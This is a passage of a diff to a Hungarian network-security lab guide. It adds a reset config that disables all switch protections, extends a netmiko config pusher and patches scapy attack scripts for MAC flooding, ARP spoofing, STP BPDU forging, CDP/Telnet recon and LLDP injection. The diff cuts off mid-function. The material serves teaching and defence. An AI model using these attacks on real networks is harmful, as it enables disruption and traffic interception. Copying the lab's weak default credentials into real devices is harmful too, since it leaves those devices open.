@@ -33,6 +33,7 @@
 14. `inventory.yml`\
 15. `configs/baseline.yml`\
 16. `configs/mitigations.yml`\
+16/b. `configs/reset.yml` (fázisonkénti előkészítés)\
 17. `push_config.py`\
 18. `verify.py`\
 19. A 12 támadó szkript (`attacker/`)
@@ -93,7 +94,7 @@ A labor néhány fájlból áll. Ezek **már a repóban vannak** (nem kell létr
 | `configs/baseline.yml` | A **sebezhető kiinduló állapot**: minden védelem KI van kapcsolva, de az eszközök elérhetők (és a Telnet szándékosan nyitva, hogy a 8. fázis bemutatható legyen). |
 | `configs/mitigations.yml` | A **12 védelem** leírása, szekciókra bontva. Szekciónként feltölthető. |
 | `push_config.py` | Ez tölti fel a YAML-ben leírt konfigurációt az eszközökre (a `netmiko` Python-csomaggal). |
-| `verify.py` | **27 ellenőrzést** futtat: megnézi, aktív-e minden védelem, és felsorolja, melyik beállítás van/nincs a helyén. Nem ad jegyet és nem pontoz. |
+| `verify.py` | **30 ellenőrzést** futtat: megnézi, aktív-e minden védelem, és felsorolja, melyik beállítás van/nincs a helyén. Nem ad jegyet és nem pontoz. |
 | `attacker/` (12 db `.py`) | A 12 támadó szkript. Mindegyiket **rendszergazdai (root) joggal** kell futtatni. |
 
 ## 4. A három szerep és a gépeik
@@ -167,8 +168,8 @@ A legegyszerűbb a Homebrew nevű csomagkezelővel. A terminálban:
 /bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"
 # 2) Python telepítése:
 brew install python
-# 3) Ellenőrzés (macOS-en a python3 a biztos név; a venv aktiválása után a python is működik):
-python3 --version
+# 3) Ellenőrzés (a venv aktiválása után a python a projekt Pythonját használja):
+python --version
 ```
 
 ### Linux (Ubuntu/Debian)
@@ -536,6 +537,18 @@ S2:
 R1:
   global:
     - hostname R1
+    # Az R1-nek is önellátónak kell lennie: SSH/Telnet elérhetőség friss
+    # eszközön is, kézi konzol-blokk nélkül (lásd a verify.py R1-checkjeit).
+    - ip domain-name lab.local
+    - crypto key generate rsa modulus 1024
+    - enable secret cisco123
+    - username admin privilege 15 secret cisco123
+    - line vty 0 4
+    - transport input telnet ssh
+    - password ciscotelnet
+    - login local
+    - exec-timeout 5 0
+    - exit
     # Router-on-a-stick: R1 egyetlen trunk-kapcsolaton (Gi0/1) éri el az összes VLAN-t.
     # A VLAN 99 (menedzsment) átjárója a Gi0/1.99 .254-en — ez a switchek default-gateway-e.
     - interface GigabitEthernet0/1
@@ -682,7 +695,9 @@ stp-guard:
 vlan-hop:
   S1:
     global:
-      - no cdp run
+      # CDP-t a 8. fázis (hardening) kapcsold ki, hogy a 8. felderítés fázisonként
+      # resetelt, tiszta baseline-ról még működjön.
+      - lldp run
     interfaces:
       FastEthernet0/1:
         - switchport nonegotiate
@@ -700,7 +715,7 @@ vlan-hop:
         - switchport access vlan 999
   S2:
     global:
-      - no cdp run
+      - lldp run
     interfaces:
       FastEthernet0/1:
         - switchport nonegotiate
@@ -786,11 +801,17 @@ ip-source-guard:
       - show ip verify source
       - show ip source binding
   S2:
+    global:
+      # PC-W statikus IP-je nincs DHCP-bindingban — statikus source binding kell,
+      # különben az ip verify source minden csomagját eldobja.
+      # A MAC-et a push_config.py interaktívan kérdezi be a feltöltéskor.
+      - ip source binding {pc_w_mac} vlan 20 172.16.20.10 interface FastEthernet0/1
     interfaces:
       FastEthernet0/1:
         - ip verify source
     post:
       - show ip verify source
+      - show ip source binding
 
 # ------------------------------------------------------------------
 # 11. LLDP felderítés -> LLDP TILTÁSA USER-PORTOKON
@@ -833,6 +854,114 @@ icmp-redirect:
       - show ip interface GigabitEthernet0/1.10 | include redirects
 ```
 
+## 16/b. `configs/reset.yml` — explicit fázis-előkészítés
+
+Minden fázis tiszta baseline-ról indul. A `python push_config.py inventory.yml --prepare <N>` parancs sorrendben a következőket tölti fel: `configs/reset.yml` → `configs/baseline.yml` → az `1..N-1` fázisok védelmei. A `reset.yml` ezért **minden mitigationt kikapcsol**, és megtisztítja a dinamikus MAC/DHCP/DAI/STP állapotokat. A PC-W statikus bindingjéhez tartozó `{pc_w_mac}` értéket a `push_config.py` a 10. fázistól (a `--prepare 10` és a védelem pushjánál is) interaktívan kérdezi be; fájlba vagy inventory mezőbe nem kerül.
+
+``` yaml
+# ------------------------------------------------------------------
+# Explicit fázis-előkészítő reset: a mitigations.yml ÁLTAL BEÁLLÍTOTT
+# védelek kikapcsolása + dinamikus állapotok tisztítása.
+# A push_config.py --prepare N ezt tölti fel elsőként, majd a baseline-t
+# és az 1..N-1. fázis védelmeit. A {pc_w_mac} értékét a pusher csak a 10.
+# fázistól (amikor a statikus binding már releváns) kérdezi be.
+# ------------------------------------------------------------------
+S1:
+  global:
+    - no ip dhcp snooping
+    - no ip arp inspection vlan 10
+    - no spanning-tree vlan 10 root primary
+    - cdp run
+    - ip http server
+    - line vty 0 4
+    - transport input telnet ssh
+    - exit
+  interfaces:
+    GigabitEthernet0/1:
+      - no ip dhcp snooping trust
+      - no ip arp inspection trust
+      - no switchport nonegotiate
+    FastEthernet0/1:
+      - no switchport port-security
+      - no ip verify source
+      - no ip arp inspection limit rate 15
+      - no spanning-tree bpduguard enable
+      - no switchport nonegotiate
+      - lldp transmit
+      - lldp receive
+      - no shutdown
+    FastEthernet0/3:
+      - no switchport port-security
+      - no switchport port-security maximum 1
+      - no ip verify source
+      - no ip dhcp snooping limit rate 5
+      - no ip arp inspection limit rate 15
+      - no spanning-tree bpduguard enable
+      - no spanning-tree guard root
+      - no switchport nonegotiate
+      - lldp transmit
+      - lldp receive
+      - no shutdown
+    FastEthernet0/24:
+      - no ip dhcp snooping trust
+      - no ip arp inspection trust
+      - no switchport nonegotiate
+      - switchport trunk native vlan 1
+      - switchport trunk allowed vlan 1,10,20,99
+    range Fa0/4 - 23:
+      - no shutdown
+      - switchport access vlan 1
+  post:
+    - clear mac address-table dynamic
+    - clear ip dhcp snooping binding
+    - clear ip arp inspection statistics
+    - clear spanning-tree detected-protocols
+
+S2:
+  global:
+    - no ip dhcp snooping
+    - no ip arp inspection vlan 10
+    - no spanning-tree vlan 10 root secondary
+    - cdp run
+    - no ip source binding {pc_w_mac} vlan 20 172.16.20.10 interface FastEthernet0/1
+    - line vty 0 4
+    - transport input telnet ssh
+    - exit
+  interfaces:
+    FastEthernet0/1:
+      - no switchport port-security
+      - no ip verify source
+      - no spanning-tree bpduguard enable
+      - no switchport nonegotiate
+      - lldp transmit
+      - lldp receive
+    FastEthernet0/24:
+      - no ip dhcp snooping trust
+      - no ip arp inspection trust
+      - no switchport nonegotiate
+      - switchport trunk native vlan 1
+      - switchport trunk allowed vlan 1,10,20,99
+    range Fa0/2 - 23:
+      - no shutdown
+      - switchport access vlan 1
+  post:
+    - clear mac address-table dynamic
+    - clear ip dhcp snooping binding
+    - clear ip arp inspection statistics
+    - clear spanning-tree detected-protocols
+
+R1:
+  interfaces:
+    GigabitEthernet0/1.10:
+      - ip redirects
+    GigabitEthernet0/1.20:
+      - ip redirects
+    GigabitEthernet0/1.99:
+      - ip redirects
+  post:
+    - clear ip dhcp binding *
+```
+
 ## 17. `push_config.py` — YAML-ból Cisco-ra töltő (netmiko)
 
 Ez a szkript olvassa be az `inventory.yml`-t és a kiválasztott konfigurációs YAML-t, majd SSH-n feltölti az eszközökre. **Már a repóban van, és nem kell módosítanod** — csak futtatod. (A tartalma referenciaként itt is megvan.)
@@ -846,18 +975,40 @@ Használat:
     python push_config.py inventory.yml configs/mitigations.yml port-security
     python push_config.py inventory.yml configs/mitigations.yml   # minden szekció
     python push_config.py inventory.yml configs/baseline.yml --dry-run
+    python push_config.py inventory.yml --prepare 11               # fázis előkészítése
+
+A --prepare N a fázisonkénti reset mechanizmus: reset.yml -> baseline.yml ->
+az 1..N-1. fázis védelmei. A {kulcs} placeholdereket a szkript az inventory.yml
+mezőiből, illetve — ha hiányoznak — interaktívan kéri be. A PC-W MAC-címét
+(`{pc_w_mac}`, az ip-source-guard statikus bindingjához) **mindig interaktívan**
+kérdezi be; nem lehet inventory-mezővel vagy CLI-kapcsolóval megadni.
 
 Megjegyzés: a pusher NEM szúr be automatikus 'exit'-et a konténerparancsok
 után — a YAML-ban azok explicit módon szerepelnek.
 """
 import argparse
+import copy
+import re
 import sys
+from pathlib import Path
 
 import yaml
 
 
 # Egy eszköz-konfigban ezek a (opcionális) kulcsok fordulhatnak elő.
 CONFIG_KEYS = {"global", "dhcp_pool", "interfaces", "post"}
+
+# A fázisokhoz tartozó védelmi szekciók (a 10 szekció 12 fázisra van szétosztva).
+PHASE_SECTIONS = {
+    1: "port-security", 2: "port-security",
+    3: "dhcp-snooping", 4: "dhcp-snooping",
+    5: "dai", 6: "stp-guard", 7: "vlan-hop", 8: "hardening",
+    9: "native-vlan-hardening", 10: "ip-source-guard",
+    11: "lldp-hardening", 12: "icmp-redirect",
+}
+
+PLACEHOLDER_RE = re.compile(r"\{([a-zA-Z_][a-zA-Z0-9_]*)\}")
+MAC_RE = re.compile(r"^(?:[0-9a-fA-F]{2}[:-]){5}[0-9a-fA-F]{2}$|^[0-9a-fA-F]{12}$|^[0-9a-fA-F]{4}\.[0-9a-fA-F]{4}\.[0-9a-fA-F]{4}$")
 
 
 def parse_interface_key(key: str):
@@ -869,67 +1020,87 @@ def parse_interface_key(key: str):
 
 def is_device_cfg(body) -> bool:
     """Igaz, ha a `body` egy eszköz-konfig (global/interfaces/dhcp_pool/post
-    kulcsokkal), nem pedig egy szekció (ami eszközneveket tartalmaz).
-    Így ugyanaz a szkript kezeli a lapos `baseline.yml`-t (eszköz → konfig)
-    és a szekciós `mitigations.yml`-t (szekció → eszköz → konfig) is."""
+    kulcsokkal), nem pedig egy szekció (ami eszközneveket tartalmaz)."""
     return isinstance(body, dict) and bool(set(body.keys()) & CONFIG_KEYS)
 
 
 def build_tasks(config: dict, section_filter: str = None):
     """A két konfig-szerkezetet egységes (szekció, eszköz, konfig) listává
-    normalizálja, majd opcionálisan szűri.
+    normalizálja, majd opcionálisan szűri. Üres/sérült YAML-nál egyértelmű hibát
+    ad, nem próbálja meg eszköz-konfigként feldolgozni a metadata-t."""
+    if not isinstance(config, dict) or not config:
+        raise ValueError("A konfiguráció üres vagy nem dictionary.")
 
-    Visszatér: (tasks, flat), ahol a `flat` jelzi, hogy lapos (eszköz-szintű)
-    fájlt dolgoztunk-e fel. Szűrő nélkül nem dob hibát; a hívó (main) dönti el,
-    hogy a nulla találat hibás-e.
-    """
-    #   - lapos (baseline.yml):   eszköz → konfig            (top-level: S1/S2/R1)
-    #   - szekciós (mitigations): szekció → eszköz → konfig  (top-level: port-security, ...)
     flat = all(is_device_cfg(body) for body in config.values())
-
     tasks = []
     if flat:
         for device_name, device_cfg in config.items():
             tasks.append((None, device_name, device_cfg))
     else:
         for section_name, section_cfg in config.items():
+            if not isinstance(section_cfg, dict):
+                raise ValueError(
+                    f"A(z) '{section_name}' szekció nem eszköz-konfigok "
+                    f"(dict) tartalmaz — ellenőrizd a YAML szerkezetét."
+                )
             for device_name, device_cfg in section_cfg.items():
+                if not is_device_cfg(device_cfg):
+                    raise ValueError(
+                        f"A(z) '{section_name}/{device_name}' nem érvényes eszköz-konfig."
+                    )
                 tasks.append((section_name, device_name, device_cfg))
 
-    # Szűrés: szekciós fájlnál szekciónévre, lapos fájlnál eszköznévre.
     if section_filter:
         tasks = [t for t in tasks
                  if (t[0] == section_filter) or (t[0] is None and t[1] == section_filter)]
     return tasks, flat
 
 
-def device_command_plan(device_cfg: dict):
+def _render(command: str, variables: dict) -> str:
+    """{kulcs} placeholderek behelyettesítése. Ismeretlen kulcs esetén hiba,
+    hogy a YAML soha ne tartalmazzon véletlenül kitöltetlen értéket."""
+    def repl(match):
+        key = match.group(1)
+        if key not in variables:
+            raise ValueError(
+                f"Hiányzó érték a(z) '{{{key}}}' placeholderhez. "
+                f"A push_config.py ezt interaktívan kérdezi be; ha nem lehet "
+                f"kérdezni, ellenőrizd az inventory.yml-t."
+            )
+        return str(variables[key])
+    return PLACEHOLDER_RE.sub(repl, command)
+
+
+def device_command_plan(device_cfg: dict, variables: dict = None):
     """Egy eszköz-konfig parancsait adja vissza rendezett lépésekben.
 
     Visszatér: (kind, label, commands) listával, ahol a `kind` vagy 'config',
     vagy 'show'. A dry-run és a tesztek ebből dolgoznak, hogy ne kelljen
-    tényleges eszközhöz csatlakozni.
-    """
+    tényleges eszközhöz csatlakozni. A `variables` opcionális; ha meg van
+    adva, a parancsokban lévő {placeholder} értékeket behelyettesíti."""
+    variables = variables or {}
     plan = []
     for section in ("global", "dhcp_pool"):
-        cmds = list(device_cfg.get(section, []))
+        cmds = [_render(c, variables) for c in device_cfg.get(section, [])]
         if cmds:
             plan.append(("config", section, cmds))
 
     for if_key, if_cmds in device_cfg.get("interfaces", {}).items():
         enter, target = parse_interface_key(if_key)
+        rendered = [_render(c, variables) for c in if_cmds]
         plan.append(("config", f"{enter} {target}",
-                     [f"{enter} {target}"] + list(if_cmds)))
+                     [_render(f"{enter} {target}", variables)] + rendered))
 
     for cmd in device_cfg.get("post", []):
-        plan.append(("show", cmd, [cmd]))
+        rendered = _render(cmd, variables)
+        plan.append(("show", rendered, [rendered]))
     return plan
 
 
-def render_plan(device_name: str, device_cfg: dict) -> str:
+def render_plan(device_name: str, device_cfg: dict, variables: dict = None) -> str:
     """A feltöltendő parancsok ember-olvasható kiírása (dry-run)."""
     lines = [f"=== {device_name} (dry-run, nincs kapcsolat) ==="]
-    for kind, label, cmds in device_command_plan(device_cfg):
+    for kind, label, cmds in device_command_plan(device_cfg, variables):
         if kind == "config":
             lines.append(f"[config] {label}")
             lines.extend(f"  {c}" for c in cmds)
@@ -938,7 +1109,8 @@ def render_plan(device_name: str, device_cfg: dict) -> str:
     return "\n".join(lines)
 
 
-def push_device(inventory: dict, device_name: str, device_cfg: dict, save: bool = True):
+def push_device(inventory: dict, device_name: str, device_cfg: dict,
+                save: bool = True, variables: dict = None):
     # A netmiko csak tényleges push esetén kell; a dry-run/tesztek így nem
     # függnek tőle.
     from netmiko import ConnectHandler
@@ -950,7 +1122,8 @@ def push_device(inventory: dict, device_name: str, device_cfg: dict, save: bool 
               f"'devices' listájában — kihagyva.")
         return False
     params = dict(inventory["devices"][device_name])
-    print(f"\n=== {device_name} ({params['host']}) ===")
+    host = params.get("host", "<nincs host>")
+    print(f"\n=== {device_name} ({host}) ===")
     try:
         conn = ConnectHandler(**params)
     except (NetmikoBaseException, SSHException, OSError) as e:
@@ -959,7 +1132,7 @@ def push_device(inventory: dict, device_name: str, device_cfg: dict, save: bool 
 
     ok = True
     try:
-        for kind, label, cmds in device_command_plan(device_cfg):
+        for kind, label, cmds in device_command_plan(device_cfg, variables):
             if kind == "config":
                 conn.send_config_set(cmds)
                 print(f"[OK] {device_name}: {label} ({len(cmds)} sor)")
@@ -967,14 +1140,17 @@ def push_device(inventory: dict, device_name: str, device_cfg: dict, save: bool 
                 out = conn.send_command(cmds[0])
                 print(f"--- {label} ---\n{out}\n")
 
-        if save:
+        if save and ok:
             conn.save_config()
             print(f"[OK] {device_name}: write memory")
     except Exception as e:
         print(f"[HIBA] {device_name}: {e}")
         ok = False
     finally:
-        conn.disconnect()
+        try:
+            conn.disconnect()
+        except Exception:
+            pass
     return ok
 
 
@@ -993,23 +1169,154 @@ def _ensure_utf8_stdout():
             pass
 
 
+def normalize_mac(value: str) -> str:
+    """MAC-cím elfogadása : / - / pontosított alakban, IOS-formátumra konvertálva."""
+    value = value.strip().lower()
+    if not MAC_RE.fullmatch(value):
+        raise ValueError("Érvénytelen MAC-cím. Példa: aa:bb:cc:dd:ee:ff")
+    octets = re.findall(r"[0-9a-f]{2}", value)
+    if len(octets) != 6:
+        raise ValueError("Érvénytelen MAC-cím. Példa: aa:bb:cc:dd:ee:ff")
+    return f"{octets[0]}{octets[1]}.{octets[2]}{octets[3]}.{octets[4]}{octets[5]}"
+
+
+def _ask(name: str) -> str:
+    """Egy hiányzó placeholder értékének interaktív bekérése."""
+    if name == "pc_w_mac":
+        print("[*] A PC-W statikus IP-source-bindingjához meg kell adni a NIC MAC-címét.")
+        print("    Linux/macOS: ip link show  /  ifconfig en0")
+        print("    Windows:     ipconfig /all  ->  Physical Address")
+        for _ in range(3):
+            raw = input("PC-W MAC (pl. aa:bb:cc:dd:ee:ff): ").strip()
+            try:
+                return normalize_mac(raw)
+            except ValueError as e:
+                print(f"[HIBA] {e}", file=sys.stderr)
+        raise ValueError("Többször hibás MAC-cím — a feltöltés megszakítva.")
+    return input(f"Add meg a(z) '{name}' értékét: ").strip()
+
+
+def collect_placeholders(tasks) -> set:
+    """A felülötendő parancsokban szereplő placeholder-kulcsok halmaza."""
+    found = set()
+    for _section, _device, cfg in tasks:
+        commands = list(cfg.get("global", [])) + list(cfg.get("dhcp_pool", []))
+        commands += list(cfg.get("post", []))
+        for cmds in cfg.get("interfaces", {}).values():
+            commands += list(cmds)
+        for command in commands:
+            found.update(PLACEHOLDER_RE.findall(command))
+    return found
+
+
+def resolve_variables(inventory: dict, needed: set, interactive: bool = True) -> dict:
+    """Inventory + interaktív kérdések alapján előállítja a placeholder-értékeket.
+
+    A PC-W MAC-címét szándékosan nem lehet inventory mezőből vagy CLI-kapcsolóval
+    megadni: a hallgatónak minden érintett futtatáskor be kell írnia.
+    """
+    variables = {k: v for k, v in inventory.items() if k != "devices"}
+    for name in sorted(needed):
+        if name == "pc_w_mac":
+            if not interactive:
+                raise ValueError(
+                    "A PC-W MAC-címét interaktívan kell megadni. "
+                    "Futtasd terminálból: python push_config.py ..."
+                )
+            variables[name] = _ask(name)
+            continue
+        if name in variables and str(variables[name]).strip():
+            continue
+        if not interactive:
+            raise ValueError(
+                f"A(z) '{name}' értékét interaktívan kell megadni. "
+                f"Futtasd terminálból: python push_config.py ..."
+            )
+        variables[name] = _ask(name)
+    return variables
+
+
+def _drop_interactive_commands(device_cfg: dict, names: set) -> dict:
+    """Egy eszköz-konfig másolata, a megadott placeholder-eket tartalmazó
+    parancsok nélkül. A reset 1–9. fázisban nem kér MAC-címet."""
+    clone = copy.deepcopy(device_cfg)
+    for key in ("global", "dhcp_pool", "post"):
+        clone[key] = [cmd for cmd in clone.get(key, [])
+                      if not (set(PLACEHOLDER_RE.findall(cmd)) & names)]
+    clone["interfaces"] = {
+        iface: [cmd for cmd in cmds
+                if not (set(PLACEHOLDER_RE.findall(cmd)) & names)]
+        for iface, cmds in clone.get("interfaces", {}).items()
+    }
+    return clone
+
+
+def prepare_tasks(root: Path, phase: int):
+    """Fázis előkészítése: reset -> baseline -> az előző fázisok védelmei."""
+    if phase not in PHASE_SECTIONS:
+        raise ValueError(f"Nincs ilyen fázis: {phase} (1-12 engedélyezett).")
+    config_dir = root / "configs"
+    reset = _load_yaml(str(config_dir / "reset.yml"))
+    baseline = _load_yaml(str(config_dir / "baseline.yml"))
+    mitigations = _load_yaml(str(config_dir / "mitigations.yml"))
+
+    # A statikus PC-W binding törlése csak a 10. fázistól releváns; az első
+    # kilenc fázis így nem kér feleslegesen MAC-címet (dry-run/CI is megy).
+    tasks = []
+    for device, cfg in reset.items():
+        if phase < 10:
+            cfg = _drop_interactive_commands(cfg, {"pc_w_mac"})
+        tasks.append((None, device, cfg))
+    tasks += [(None, device, cfg) for device, cfg in baseline.items()]
+    previous = []
+    for n in range(1, phase):
+        section = PHASE_SECTIONS[n]
+        if section not in previous:
+            previous.append(section)
+    for section in previous:
+        for device, cfg in mitigations[section].items():
+            tasks.append((section, device, cfg))
+    return tasks
+
+
 def main(argv=None):
     _ensure_utf8_stdout()
     parser = argparse.ArgumentParser(
         description="YAML-ban definiált Cisco konfiguráció feltöltése (netmiko)."
     )
     parser.add_argument("inventory", help="inventory.yml útvonala")
-    parser.add_argument("config", help="baseline.yml vagy mitigations.yml")
+    parser.add_argument("config", nargs="?", default=None,
+                        help="baseline.yml vagy mitigations.yml")
     parser.add_argument("filter", nargs="?", default=None,
                         help="szekció- (mitigations) vagy eszköznév (baseline)")
+    parser.add_argument("--prepare", type=int, metavar="N", default=None,
+                        help="fázis előkészítése: reset + baseline + 1..N-1 védelmek")
     parser.add_argument("--dry-run", action="store_true",
                         help="csak kiírja a parancsokat, nem csatlakozik")
     args = parser.parse_args(argv)
 
     inventory = _load_yaml(args.inventory)
-    config = _load_yaml(args.config)
 
-    tasks, flat = build_tasks(config, args.filter)
+    if args.prepare is not None:
+        if args.config or args.filter:
+            parser.error("--prepare nem használható config/filter argumentummal")
+        root = Path(args.inventory).resolve().parent
+        try:
+            tasks = prepare_tasks(root, args.prepare)
+        except (ValueError, OSError, yaml.YAMLError) as e:
+            print(f"[HIBA] {e}", file=sys.stderr)
+            sys.exit(1)
+        flat = True
+        print(f"\n########## FÁZIS ELŐKÉSZÍTÉSE: {args.prepare} ##########")
+    else:
+        if not args.config:
+            parser.error("meg kell adni a config fájlt vagy a --prepare N kapcsolót")
+        config = _load_yaml(args.config)
+        try:
+            tasks, flat = build_tasks(config, args.filter)
+        except ValueError as e:
+            print(f"[HIBA] {e}", file=sys.stderr)
+            sys.exit(1)
 
     if flat and args.filter:
         print(f"[MEGJEGYZÉS] A(z) '{args.config}' lapos (eszköz-szintű) fájl; "
@@ -1020,13 +1327,24 @@ def main(argv=None):
               f"'{args.config}' fájlban.")
         sys.exit(1)
 
+    # Interaktív placeholder-feloldás: a MAC-et akkor kérdezzük be, amikor
+    # tényleg szükséges (pl. az ip-source-guard statikus bindingje).
+    try:
+        variables = resolve_variables(
+            inventory, collect_placeholders(tasks),
+            interactive=sys.stdin.isatty(),
+        )
+    except ValueError as e:
+        print(f"[HIBA] {e}", file=sys.stderr)
+        sys.exit(1)
+
     if args.dry_run:
         current_section = object()
         for section_name, device_name, device_cfg in tasks:
             if section_name is not None and section_name != current_section:
                 print(f"\n########## SZEKCIÓ: {section_name} ##########")
                 current_section = section_name
-            print(render_plan(device_name, device_cfg))
+            print(render_plan(device_name, device_cfg, variables))
         print("\nKész (dry-run): semmi nem került feltöltésre.")
         return
 
@@ -1036,7 +1354,7 @@ def main(argv=None):
         if section_name is not None and section_name != current_section:
             print(f"\n########## SZEKCIÓ: {section_name} ##########")
             current_section = section_name
-        if not push_device(inventory, device_name, device_cfg):
+        if not push_device(inventory, device_name, device_cfg, variables=variables):
             label = f"{section_name}/{device_name}" if section_name else device_name
             failures.append(label)
 
@@ -1052,7 +1370,7 @@ if __name__ == "__main__":
 
 ## 18. `verify.py` — automatizált ellenőrzés
 
-Ez a szkript **már a repó gyökerében van** (`verify.py`) — nem kell létrehoznod. 27 ellenőrzést futtat, és megnézi, hogy minden védelmi beállítás a helyén van-e. **Nem ad jegyet és nem pontoz** — csak felsorolja, melyik ellenőrzés ment át (Pipa) és melyik nem (Hiba). Futtatása (a részletek a 24. fejezetben):
+Ez a szkript **már a repó gyökerében van** (`verify.py`) — nem kell létrehoznod. 30 ellenőrzést futtat, és megnézi, hogy minden védelmi beállítás a helyén van-e. **Nem ad jegyet és nem pontoz** — csak felsorolja, melyik ellenőrzés ment át (Pipa) és melyik nem (Hiba). Futtatása (a részletek a 24. fejezetben):
 
 ``` bash
 python verify.py inventory.yml              # ellenőrzés
@@ -1098,9 +1416,9 @@ Az interfész első argumentuma opcionális: megadás nélkül a szkript az els�
 nem-loopback interfészt választja (eth0 / en0 / Ethernet).
 """
 import random, sys
-from scapy.all import Ether, IP, UDP, sendp, conf, getmacbyip
+from scapy.all import Ether, IP, UDP, sendp, conf
 
-from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
+from _common import pick_iface, ensure_utf8_stdout, ensure_privileges, gateway_mac
 
 GATEWAY_IP = "172.16.10.1"
 ATTACKER_IP = "172.16.10.66"
@@ -1116,7 +1434,7 @@ def main():
     iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     count = int(sys.argv[2]) if len(sys.argv) > 2 else 10000
     conf.iface = iface
-    dst_mac = sys.argv[3] if len(sys.argv) > 3 else getmacbyip(GATEWAY_IP)
+    dst_mac = sys.argv[3] if len(sys.argv) > 3 else gateway_mac(GATEWAY_IP)
     if not dst_mac:
         print("[HIBA] Nem sikerült feloldani a gateway MAC-ét. Add meg 3. argumentumként: "
               "python mac_flood.py <iface> 10000 <gateway-mac>", file=sys.stderr)
@@ -1337,6 +1655,9 @@ from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
 
 def get_mac(ip, iface):
     ans, _ = arping(ip, iface=iface, verbose=0)
+    if not ans:
+        raise ValueError(f"Nem sikerült feloldani a(z) {ip} MAC-címét — "
+                         f"ellenőrizd az interfészt és a VLAN-t.")
     return ans[0][1].src
 
 
@@ -1352,7 +1673,11 @@ def main():
               file=sys.stderr)
         sys.exit(1)
     conf.iface = iface
-    vmac, gmac = get_mac(victim, iface), get_mac(gateway, iface)
+    try:
+        vmac, gmac = get_mac(victim, iface), get_mac(gateway, iface)
+    except ValueError as e:
+        print(f"[HIBA] {e}", file=sys.stderr)
+        sys.exit(1)
     print(f"[*] áldozat {victim} @ {vmac} | gw {gateway} @ {gmac}")
     try:
         while True:
@@ -1396,10 +1721,16 @@ LLC = b"\x42\x42\x03"   # 802.2 LLC: DSAP/SSAP=STP, control=UI
 
 
 def stp_config_bpdu(root_id, bridge_id):
-    return (b"\x00\x00\x00\x00"                     # proto id, verzió, típus, flag-ek
-            + root_id + b"\x00\x00"                 # root id, path cost
-            + bridge_id + b"\x80\x01"               # bridge id, port id
-            + b"\x14\x00\x14\x00\x04\x00\x0a\x00")  # age-ek / forward delay
+    """IEEE 802.1D Config BPDU — 35 bájt: 5 fejléc + 8 + 4 + 8 + 2 + 8."""
+    header = b"\x00\x00"       # protocol identifier
+    header += b"\x00"          # protocol version
+    header += b"\x00"          # BPDU type = config
+    header += b"\x00"          # flags
+    path_cost = b"\x00\x00\x00\x00"  # 4 bájt (nem 2!)
+    timers = b"\x14\x00\x14\x00\x04\x00\x0a\x00"
+    bpdu = header + root_id + path_cost + bridge_id + b"\x80\x01" + timers
+    assert len(bpdu) == 35
+    return bpdu
 
 
 def main():
@@ -1476,9 +1807,9 @@ Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\cdp_telnet_recon.py "Ethernet" 10.0.99.1
 """
 import socket, sys
-from scapy.all import sniff, Ether, SNAP
+from scapy.all import Ether, SNAP
 
-from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
+from _common import pick_iface, ensure_utf8_stdout, ensure_privileges, sniff_for
 
 def is_cdp(pkt):
     # CDP: 802.2 LLC/SNAP, Cisco OUI, PID 0x2000 (dst 01:00:0c:cc:cc:cc)
@@ -1506,7 +1837,7 @@ def main():
     if mgmt_ip:
         telnet_probe(mgmt_ip)
     print(f"[*] CDP-figyelés a(z) {iface}-n (30 mp)...")
-    sniff(iface=iface, lfilter=is_cdp, prn=parse_cdp, store=0, timeout=30)
+    sniff_for(30, iface=iface, lfilter=is_cdp, prn=parse_cdp)
 
 if __name__ == "__main__":
     main()
@@ -1609,17 +1940,26 @@ Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\lldp_recon.py "Ethernet" [--inject]
 """
 import sys
-from scapy.all import sniff, Ether, sendp, conf
+from scapy.all import Ether, sendp, conf
 
-from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+from _common import (pick_iface, mac_of, ensure_utf8_stdout,
+                     ensure_privileges, sniff_for)
 
 LLDP_DST, LLDP_ETHTYPE = "01:80:c2:00:00:0e", 0x88CC
 
+
+def tlv(tlv_type, payload):
+    """LLDP TLV fejléc: 7 bit típus + 3 bit hossz, 16 bitben csomagolva."""
+    if len(payload) > 511:
+        raise ValueError("Túl hosszú LLDP TLV payload")
+    return ((tlv_type << 9) | len(payload)).to_bytes(2, "big") + payload
+
+
 def build_fake_lldp(our_mac):
-    chassis = b"\x02\x07\x04" + bytes.fromhex(our_mac.replace(":", ""))
-    port = b"\x04\x05\x03\x00\x12\x46\x61\x30\x2f\x38"
-    ttl = b"\x06\x02\x00\x78"
-    return chassis + port + ttl + b"\x00"
+    chassis = tlv(1, b"\x04" + bytes.fromhex(our_mac.replace(":", "")))
+    port = tlv(2, b"\x03" + b"Fa0/8")       # subtype 3 = interface name
+    ttl = tlv(3, b"\x00\x78")               # 120 másodperc
+    return chassis + port + ttl + tlv(0, b"")  # End-of-LLDPDU: 00 00
 
 def show_lldp(pkt):
     print(f"[+] LLDPDU látva: {pkt[Ether].src}, {len(pkt)} bájt")
@@ -1638,8 +1978,9 @@ def main():
         for _ in range(5):
             sendp(frame, verbose=0, iface=iface)
     print(f"[*] LLDP-figyelés a(z) {iface}-n 30 mp-ig...")
-    sniff(iface=iface, lfilter=lambda p: Ether in p and p[Ether].type == LLDP_ETHTYPE,
-          prn=show_lldp, store=0, timeout=30)
+    sniff_for(30, iface=iface,
+              lfilter=lambda p: Ether in p and p[Ether].type == LLDP_ETHTYPE,
+              prn=show_lldp)
 
 if __name__ == "__main__":
     main()
@@ -1669,6 +2010,9 @@ from _common import pick_iface, mac_of, ip_of, ensure_utf8_stdout, ensure_privil
 
 def resolve(ip, iface):
     ans, _ = arping(ip, iface=iface, verbose=0)
+    if not ans:
+        raise ValueError(f"Nem sikerült feloldani a(z) {ip} MAC-címét — "
+                         f"ellenőrizd az interfészt és a VLAN-t.")
     return ans[0][1].src
 
 def main():
@@ -1684,8 +2028,16 @@ def main():
         sys.exit(1)
     prefix = sys.argv[4] if len(sys.argv) > 4 else "0.0.0.0/0"
     conf.iface = iface
-    vmac = resolve(victim, iface)
-    att_ip = ip_of(iface) or "172.16.10.66"
+    try:
+        vmac = resolve(victim, iface)
+    except ValueError as e:
+        print(f"[HIBA] {e}", file=sys.stderr)
